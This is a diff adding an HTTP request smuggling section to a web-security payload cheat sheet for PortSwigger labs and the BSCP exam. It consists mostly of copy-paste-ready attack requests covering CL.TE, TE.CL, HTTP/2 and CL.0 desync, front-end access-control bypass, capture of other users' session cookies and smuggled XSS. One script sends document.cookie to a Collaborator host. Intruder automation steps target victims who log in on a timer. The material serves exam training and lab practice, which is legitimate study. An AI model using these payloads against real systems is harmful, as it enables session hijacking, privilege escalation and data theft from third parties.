@@ -28,7 +28,7 @@ topics still to be filled in.
 | 6 | [Cross-Origin Resource Sharing (CORS)](#cross-origin-resource-sharing-cors) | TODO |
 | 7 | [XML External Entity (XXE) Injection](#xml-external-entity-xxe-injection) | TODO |
 | 8 | [SSRF](#ssrf) | TODO |
-| 9 | [HTTP Request Smuggling](#http-request-smuggling) | TODO |
+| 9 | [HTTP Request Smuggling](#http-request-smuggling) | Filled |
 | 10 | [OS Command Injection](#os-command-injection) | TODO |
 | 11 | [Path Traversal](#path-traversal) | TODO |
 | 12 | [Access Control Vulnerabilities](#access-control-vulnerabilities) | TODO |
@@ -1369,7 +1369,626 @@ javascript:document.location='https://YOUR-COLLABORATOR.oastify.com/?c='+documen
 
 ## HTTP Request Smuggling {#http-request-smuggling}
 
-> **TODO** - add HTTP Request Smuggling payloads.
+Payloads from the verified write-up ([Http Request Smuggling](/posts/http-request-smuggling/)) plus the exam variants built from it. Every request below was solved in a real PortSwigger lab or in a mystery BSCP-style lab — priority order is **blog payloads first, skill variants second, official PortSwigger solutions third** (the write-up keeps steps the official solutions skip).
+
+Copy-paste ready: replace `<TARGET>` with the lab hostname, `<YOUR_SESSION>` with your session cookie, `<EXPLOIT_HOST>` with the exploit-server host, `<CSRF>` with the CSRF token, `<RANDOM_HEADER>` with the front-end header you recovered. All line breaks are CRLF. Before pasting any request into Repeater: **uncheck "Update Content-Length"** and **turn on "Hide non-printable characters"**.
+
+### Burp Repeater setup (before every payload)
+
+1. Inspector → Request Attributes → **downgrade to HTTP/1.1** (skip for HTTP/2 labs).
+2. Right-click → **Change request method** (GET → POST).
+3. Repeater gear → **uncheck Update Content-Length**.
+4. Delete every unnecessary header between `Host` and `Content-Type`.
+5. Turn on **Hide non-printable characters** so `\r\n` and trailing chars count.
+6. Keep only `Host`, `Content-Type`, `Content-Length`, and (when needed) `Transfer-Encoding`.
+7. HTTP/2 labs: enable **Allow HTTP/2 ALPN override**; type CRLF inside Inspector header values as literal bytes.
+8. CL.0: add `Connection: Keep-Alive`, enable **HTTP/1 connection reuse**, put both tabs in a group → **Send group in sequence (single connection)**.
+
+TE obfuscation values to try: `Transfer-Encoding: xchunked`, `Transfer-Encoding : chunked`, `Transfer-Encoding:[tab]chunked`, empty `Transfer-Encoding:`, duplicate `Transfer-Encoding: chunked` + `Transfer-Encoding: foo=bar`.
+
+### Identification (non-destructive)
+
+**Smoke test:** a request with both headers hangs/timeout → front-end uses CL; returns `Invalid request` / 400 → front-end uses TE. Shortcut: **hangs = CL, Invalid = TE**.
+
+**Scanner hint only:** right-click → Extensions → **HTTP Request Smuggler → Smuggle Probe** (once on `/`, once on the HTTP/2 request). Reports `CL.TE`, `TE.CL`, `TE.TE`, `H2.CL`, `H2.TE`, `multiCase`, `dualchunk`, `delayed response`. `multiCase` / `dualchunk` → obfuscation/duplicate TE needed (Lab 3). It misses the HTTP/2 family — always confirm by hand.
+
+**Probe table** (all probes: `Content-Length: 6` + `Transfer-Encoding: chunked`, body shown):
+
+| Probe | Body | Response | Verdict |
+|---|---|---|---|
+| A1 | `3\r\nabc\r\nX` | hangs / timeout | **CL.TE** |
+| A2 | `1\r\nabc\r\nX` | instant `Invalid request` | front-end uses TE (TE.CL candidate) |
+| A3 | `0\r\n\r\nX` | hangs → back-end CL (TE.CL); 200 → back-end TE (TE.TE candidate) | — |
+| A4 | A3 body + 2nd obfuscated TE header | hangs → TE.TE | **TE.TE confirmed** |
+
+**Confirm with a harmless cross-request differential:** smuggle a request to a non-existent path (`/404`) and send a normal request on the same connection — a 404 derived from your bytes proves the desync. **Never confirm with `/admin/delete...`.**
+
+**HTTP/2 probes (the scanner never reports these)** — keep native HTTP/2, attack + normal request on one connection:
+
+1. **H2.CL** — `POST / HTTP/2` with body `x=1` + embedded `GET /nope HTTP/1.1 ...` → 404 for your path on the follow-up.
+2. **H2.TE via CRLF** — header `foo: bar\r\nTransfer-Encoding: chunked` + body `0\r\n\r\n` + smuggled request → 404 for your path.
+3. **Request splitting** — header value `bar\r\n\r\nGET /nope HTTP/1.1\r\nHost: <TARGET>` → repeat until your connection receives someone else's 302.
+4. **CL.0** — POST a static file with an inflated `Content-Length` → hang means the back-end never reads the body.
+5. **Queue poisoning** — repeat a malformed prefix → your connection receives someone else's 302 + session.
+
+**Recon hints for a desync:** `Server` / `Via` / `X-Cache` / `X-Served-By` headers; `/admin` answering 403 "blocked" before the app; browser speaking HTTP/2 (HTTP/1.1 downgrade behind it); a POST endpoint with a controllable body; a reflected input (search box, echoed `User-Agent`); a front-end that rewrites/ adds headers.
+
+### Byte counting rules
+
+- `\r` = 1 byte, `\n` = 1 byte → `\r\n` = 2 bytes. Chunk sizes are **hex**, `Content-Length` is **decimal**.
+- Chunk terminator `0\r\n\r\n` = 5 bytes.
+- **CL.TE +1 rule:** a prefix delivered after the 0-chunk needs `Content-Length` = prefix bytes + 1, so the back-end reads slightly past it.
+- **TE.CL:** the outer `Content-Length` covers only the chunk-size line (`XX\r\n` → 4 bytes when the chunk size is two hex digits); the hex chunk size is the byte length of the smuggled request text **excluding** the final `0\r\n\r\n`. When the chunk is cut right before the inner request's blank line, the chunk terminator's `\r\n` **doubles as that blank line** — this is why the verified sizes `56`, `5c`, `70`, `81`, `87` work.
+- Read the hex length by selecting the smuggled text in Inspector (92 = `5c`, 94 = `5e`, 112 = `70`, 129 = `81`, 135 = `87`).
+- **Capture rule:** stored request without the full Cookie → grow the inner `Content-Length`; timeout → the claimed length is bigger than the victim's request, shrink it.
+- Recompute outer CL, inner CL, and hex chunk size after **every** edit.
+
+### Lab: HTTP request smuggling, basic CL.TE vulnerability
+
+Attack request:
+
+```http
+POST / HTTP/1.1
+Host: <TARGET>
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 6
+Transfer-Encoding: chunked
+
+0
+
+G
+```
+
+Normal request (same connection):
+
+```http
+POST / HTTP/1.1
+Host: <TARGET>
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 0
+
+foo=bar
+```
+
+- Front-end (CL 6) forwards `0\r\n\r\nG`; back-end (TE) reads the 0-chunk as the terminator, so the leftover `G` prefixes the next request → `GPOST`:
+
+```http
+HTTP/1.1 403 Forbidden
+Content-Type: application/json; charset=utf-8
+X-Frame-Options: SAMEORIGIN
+Connection: close
+Content-Length: 27
+
+"Unrecognized method GPOST"
+```
+
+### Lab: HTTP request smuggling, basic TE.CL vulnerability
+
+Attack request:
+
+```http
+POST / HTTP/1.1
+Host: <TARGET>
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 4
+Transfer-Encoding: chunked
+
+56
+GPOST / HTTP/1.1
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 6
+
+0
+```
+
+Normal request:
+
+```http
+POST / HTTP/1.1
+Host: <TARGET>
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 3
+
+foo=bar
+```
+
+- Chunk `56` = 86 bytes of smuggled request (excluding `0\r\n\r\n`). Front-end (TE) ends at the 0-chunk and forwards everything; back-end (CL 4) treats the rest of the socket as the next request → poisoned method.
+
+### Lab: HTTP request smuggling, obfuscating the TE header
+
+Detection: `0\r\n\r\nX` returns 200 (both sides read TE), so a second obfuscated TE header makes them disagree.
+
+Attack request:
+
+```http
+POST / HTTP/1.1
+Host: <TARGET>
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 4
+Transfer-Encoding: chunked
+Transfer-Encoding: foo=bar
+
+5c
+GPOST / HTTP/1.1
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 11
+
+x=1
+0
+```
+
+Normal request: `POST /` with `Content-Length: 0` and body `foo=bar`.
+
+- `x=1\r\n0\r\n\r\n` = 10 bytes → inner `Content-Length: 11` (+1 rule). Smuggled request = 92 bytes = `5c` (Inspector shows `05c`).
+
+### Lab: confirming a CL.TE vulnerability via differential responses
+
+Attack request:
+
+```http
+POST / HTTP/1.1
+Host: <TARGET>
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 35
+Transfer-Encoding: chunked
+
+0
+
+GET /404 HTTP/1.1
+X-Ignore: X
+```
+
+Normal request: `POST /` with `Content-Length: 0` and body `foo=bar` → returns the smuggled **404** (use this as the safe confirmation, not the delete).
+
+### Lab: confirming a TE.CL vulnerability via differential responses
+
+Attack request:
+
+```http
+POST / HTTP/1.1
+Host: <TARGET>
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 4
+Transfer-Encoding: chunked
+
+5e
+POST /404 HTTP/1.1
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 11
+
+x=1
+0
+```
+
+Normal request: `POST /` with `Content-Length: 0` and body `foo=bar` → 404 confirms TE.CL.
+
+### Lab: Exploiting CL.TE to bypass front-end security controls
+
+Admin probe (read-only — do this first):
+
+```http
+POST / HTTP/1.1
+Host: <TARGET>
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 115
+Transfer-Encoding: chunked
+
+0
+
+GET /admin HTTP/1.1
+Host: localhost
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 5
+
+x=
+```
+
+Attack request (lab final step):
+
+```http
+POST / HTTP/1.1
+Host: <TARGET>
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 146
+Transfer-Encoding: chunked
+
+3
+abc
+0
+
+GET /admin/delete?username=carlos HTTP/1.1
+Host: localhost
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 4
+
+x=
+```
+
+Normal request: `POST /` with `Content-Length: 0` and body `foo=bar`.
+
+- The admin panel only answers to `Host: localhost`. Front-end (CL) forwards the whole body, back-end (TE) ends at the 0-chunk and runs the smuggled request as the next one — bypassing the front-end path filter.
+
+### Lab: Exploiting TE.CL to bypass front-end security controls
+
+Admin probe (read-only — verified 112 bytes = `70`):
+
+```http
+POST / HTTP/1.1
+Host: <TARGET>
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 4
+Transfer-Encoding: chunked
+
+70
+GET /admin HTTP/1.1
+Host: localhost
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 13
+
+x=1
+0
+```
+
+Attack request (blog form, chunk `81`):
+
+```http
+POST / HTTP/1.1
+Host: <TARGET>
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 4
+Transfer-Encoding: chunked
+
+81
+GET /admin/delete?username=carlos HTTP/1.1
+Host: localhost
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 7
+
+0
+```
+
+- Chunk `81` = 129 bytes; it stops right after `Content-Length: 7\r\n`, so the chunk terminator `\r\n` serves as the inner request's blank line, and inner `Content-Length: 7` = `0\r\n\r\n` (5 bytes) + 2 bytes of the next request.
+- Verified live variant (mystery TE.CL lab, also solved with the blog method): keep `x=1` inside the chunk → chunk `87` = 135 bytes with inner `Content-Length: 13`, `Host: localhost`:
+
+```http
+POST / HTTP/1.1
+Host: <TARGET>
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 4
+Transfer-Encoding: chunked
+
+87
+GET /admin/delete?username=carlos HTTP/1.1
+Host: localhost
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 13
+
+x=1
+```
+
+### Lab: Exploiting CL.TE to reveal front-end request rewriting
+
+Reflection probe (search box reflects the smuggled request, showing every header the front-end added):
+
+```http
+POST / HTTP/1.1
+Host: <TARGET>
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 124
+Transfer-Encoding: chunked
+
+0
+
+POST / HTTP/1.1
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 200
+Connection: close
+
+search=test
+```
+
+- The reflected source shows the added header, e.g. `X-<random>-Ip: 120.88.35.142`. This part cost ~40 minutes in the real lab — **never guess the header name**.
+
+Admin probe with the recovered header:
+
+```http
+POST / HTTP/1.1
+Host: <TARGET>
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 143
+Transfer-Encoding: chunked
+
+0
+
+GET /admin HTTP/1.1
+X-<random>-Ip: 127.0.0.1
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 10
+Connection: close
+
+x=1
+```
+
+Attack request: same shape as above but with `GET /admin/delete?username=carlos HTTP/1.1` and outer `Content-Length: 166`.
+
+### Lab: Exploiting HTTP request smuggling to capture other users' requests
+
+Attack request:
+
+```http
+POST / HTTP/1.1
+Host: <TARGET>
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 275
+Transfer-Encoding: chunked
+
+0
+
+POST /post/comment HTTP/1.1
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 950
+Cookie: session=<YOUR_SESSION>
+
+csrf=<CSRF>&postId=5&name=Carlos+Montoya&email=carlos%40normal-user.net&website=&comment=test
+```
+
+- The oversized inner `Content-Length` makes the victim's next request become the stored comment body, cookies included. Refresh the post page, extract the victim's `session=` value, and visit `/my-account`.
+- Stored but cookie incomplete → grow the inner `Content-Length` (the official 400 was too short); timeout → shrink it.
+
+### Lab: Exploiting HTTP request smuggling to deliver reflected XSS
+
+Confirm the reflection first (the scanner does **not** flag this):
+
+```http
+GET /post?postId=5 HTTP/2
+Host: <TARGET>
+User-Agent: a"/><script>alert(1)</script>
+```
+
+```html
+<input required type="hidden" name="userAgent" value="a"/><script>alert(1)</script>
+```
+
+Attack request:
+
+```http
+POST / HTTP/1.1
+Host: <TARGET>
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 150
+Transfer-Encoding: chunked
+
+0
+
+GET /post?postId=5 HTTP/1.1
+User-Agent: a"/><script>alert(1)</script>
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 5
+
+x=1
+```
+
+### Lab: H2.CL request smuggling
+
+Attack request (native HTTP/2 — do not downgrade):
+
+```http
+POST / HTTP/2
+Host: <TARGET>
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 5
+
+x=1
+GET /resources/js HTTP/1.1
+Host: <EXPLOIT_HOST>
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 3
+
+x=
+```
+
+Normal request: `GET / HTTP/2` → repeat ~3-4× until you get `302` to `<EXPLOIT_HOST>/resources/js/`.
+
+- Detection variant: smuggle `GET /asdfasdfasdf HTTP/1.1` + `X-Ignore: x` → 404 on the follow-up proves H2.CL (the pair sometimes returns 200 while the victim's request is interleaved — keep sending).
+- Exploit server: Content-Type `text/javascript; charset=utf-8`, body `alert(document.cookie);`, file path `/resources/js`.
+
+### Lab: HTTP/2 request smuggling via CRLF injection
+
+Detection — Inspector → Request headers → add:
+
+```text
+Name : foo
+Value : bar\r\nTransfer-Encoding: chunked
+```
+
+Attack request:
+
+```http
+POST / HTTP/2
+Host: <TARGET>
+Content-Type: application/x-www-form-urlencoded
+Transfer-Encoding: chunked
+
+0
+
+POST / HTTP/1.1
+Host: <TARGET>
+Cookie: session=<YOUR_SESSION>
+Content-Length: 1000
+Content-Type: application/x-www-form-urlencoded
+
+search=test
+```
+
+Normal request: `GET / HTTP/2` → 404 confirms the desync.
+
+- "Recent searches" stores the victim's request tied to the session cookie. View the home page to read the captured request (includes `User-Agent (Victim)`), swap your `session=` cookie, and visit `/my-account`.
+- `Content-Length: 1000` is sized to capture the full victim request; grow/shrink it as needed. The victim visits every ~15 s — automate with Intruder instead of manual re-sends.
+
+### Lab: Response queue poisoning via H2.TE request smuggling
+
+Attack request (native HTTP/2 — the scanner only reports anything here when you point it at the HTTP/2 request):
+
+```http
+POST /asdfafdasf HTTP/2
+Host: <TARGET>
+Content-Type: application/x-www-form-urlencoded
+Transfer-Encoding: chunked
+
+0
+
+GET /asfasfasfasf HTTP/1.1
+Host: <TARGET>
+```
+
+- Detection: `POST / HTTP/2` + `Transfer-Encoding: chunked` + body `0\r\n\r\nGET /asfasfasfasf HTTP/1.1\r\nX-Ignore: X`, follow-up `GET / HTTP/2` → 404.
+- Automate in Intruder: Sniper, **Null payloads → continue indefinitely**, custom resource pool → **maximum concurrent 1, delay 800 ms**, Update Content-Length **unchecked**. First send a normal `GET /` and reuse its `session=...` cookie on the attack requests.
+- A `302` with `Set-Cookie: session=...` is the admin login — reuse that cookie and go to `/my-account` (delete `carlos` only as the lab's final step).
+
+### Lab: HTTP/2 request splitting via CRLF injection
+
+Detection — Inspector → Request headers → add a header whose value splits the request (send the request to a non-existent path so your own response is a 404):
+
+```text
+Name : foo
+Value : bar\r\n\r\nGET /asdfadf HTTP/1.1\r\nHost: <TARGET>
+```
+
+- The front-end downgrades the request and appends its own `\r\n\r\n`, which completes the smuggled request and poisons the response queue.
+- Send repeatedly until your connection receives the admin login 302; copy the `Set-Cookie: session=...` value:
+
+```http
+HTTP/2 302 Found
+Location: /my-account?id=administrator
+Set-Cookie: session=<ADMIN_SESSION>; Secure; HttpOnly; SameSite=None
+```
+
+- If two sessions appear, test each with a request for an existing path to find the admin one. The admin logs in every ~10 s — use the Intruder null-payload loop.
+
+### Lab: CL.0 request smuggling
+
+Detection — POST a static endpoint with an inflated `Content-Length` and no body; a hang means the back-end ignores the body length:
+
+```http
+POST /resources/images/blog.svg HTTP/1.1
+Host: <TARGET>
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 20
+```
+
+Attack request (add `Connection: Keep-Alive`, enable HTTP/1 connection reuse, and use a **tab group → Send group in sequence (single connection)** with a normal `GET / HTTP/1.1`):
+
+```http
+POST /resources/images/blog.svg HTTP/1.1
+Host: <TARGET>
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 35
+Connection: Keep-Alive
+
+GET /admin HTTP/1.1
+X-Ignore: X
+```
+
+- The normal request returns the smuggled response — start with `/admin` (read-only), then change the path to the lab's final step and recount the body length. Try other `/resources/*` static files if this endpoint is not vulnerable.
+
+### Exam-ready variant payloads
+
+**Foothold — steal a user/admin session (never destructive)**
+
+```http
+POST / HTTP/1.1
+Host: <TARGET>
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 35
+Transfer-Encoding: chunked
+
+0
+
+GET /404 HTTP/1.1
+X-Ignore: X
+```
+
+Send it, then a normal request on the same connection; a 404 proves the desync. Only after that swap your goal in: `Host: localhost` + `/admin` (read-only) for privilege escalation, or the comment/search capture payloads above for a victim session.
+
+```http
+POST /post/comment HTTP/1.1
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 950
+Cookie: session=<YOUR_SESSION>
+
+csrf=<CSRF>&postId=5&name=Carlos+Montoya&email=carlos%40normal-user.net&website=&comment=test
+```
+
+**Privilege escalation — read-only admin check before anything else**
+
+```http
+POST / HTTP/1.1
+Host: <TARGET>
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 4
+Transfer-Encoding: chunked
+
+70
+GET /admin HTTP/1.1
+Host: localhost
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 13
+
+x=1
+0
+```
+
+CL.TE equivalent: the Lab 6 admin probe (`Content-Length: 115`, inner `GET /admin HTTP/1.1` + `Host: localhost`). When the front-end adds a header instead, recover it from the reflection probe first and smuggle `X-<random>-Ip: 127.0.0.1`.
+
+**Data exfiltration — smuggled XSS with cookie exfiltration (Lab 10 variant)**
+
+```http
+POST / HTTP/1.1
+Host: <TARGET>
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 219
+Transfer-Encoding: chunked
+
+0
+
+GET /post?postId=5 HTTP/1.1
+User-Agent: a"/><script>document.location='https://YOUR-COLLABORATOR.oastify.com/?c='+document.cookie</script>
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 5
+
+x=1
+```
+
+- Changing the `User-Agent` value changes the outer `Content-Length` — this 219 was computed for the exfil payload above; recount after any edit.
+
+**Data exfiltration — H2.CL exploit-server variant**
+
+Exploit server body: `document.location='https://YOUR-COLLABORATOR.oastify.com/?c='+document.cookie;` with `Content-Type: text/javascript; charset=utf-8` and file path `/resources/js`, then use the Lab 11 attack request with `<EXPLOIT_HOST>`.
+
+**Timed-victim automation (Intruder) — for labs where the victim/admin visits on a timer**
+
+1. Send the attack request to Intruder, attack type **Sniper**.
+2. Payload: **Null payloads** — generate 1000 or continue indefinitely.
+3. Uncheck **Update Content-Length**.
+4. Resource pool → new pool → **maximum concurrent requests 1** → delay **300–800 ms** (800 ms verified for response queue poisoning).
+5. Start and watch for `302` + `Set-Cookie: session=...` (admin login) or the differential `404`.
+
+**MCP solvers — protocol toggle note**
+
+If driving Burp through MCP, check the response status line of `send_http1_request`, not the tool name: if the target answers `HTTP/2`, classic CL.TE/TE.CL can never land — set `project_options.http.http2.enable_http2 = false` first, and restore it to `true` after solving. Native HTTP/2 labs keep `enable_http2 = true`.
+
+### Under pressure — the documented mistakes
+
+- **Update Content-Length left ON** → every probe returns a clean 200. Untick it per tab.
+- **Counting with non-printable characters hidden** → off-by-one `Content-Length`.
+- **Sending attack + normal request on separate connections** → no cross-request effect ever appears; use a tab group / single connection / HTTP/1 connection reuse.
+- **Concluding "no smuggling" after clean classic probes** on an HTTP/2 site → H2.CL, H2.TE, splitting and queue poisoning are invisible to them; switch to native HTTP/2.
+- **Guessing the front-end's added header** → `/admin` stays 403; read the real `X-<random>-Ip` from the reflection first.
+- **Manual re-sends against a timer-based victim** → use the Intruder null-payload loop.
+- **Editing a smuggled request without recomputing** outer CL, inner CL, and hex chunk size.
+- **Forgetting `/admin` may need `Host: localhost` or the reflected `X-<random>-Ip: 127.0.0.1`.**
+- **Assuming a 400/200 proves the class** → require the cross-request differential effect (404 for your path, poisoned method, captured victim request, admin page).
+- **Using the lab's `/admin/delete?username=carlos` as a confirmation step** → it is the lab objective only; in the exam confirm first with a read-only request.
 
 ## OS Command Injection {#os-command-injection}
 
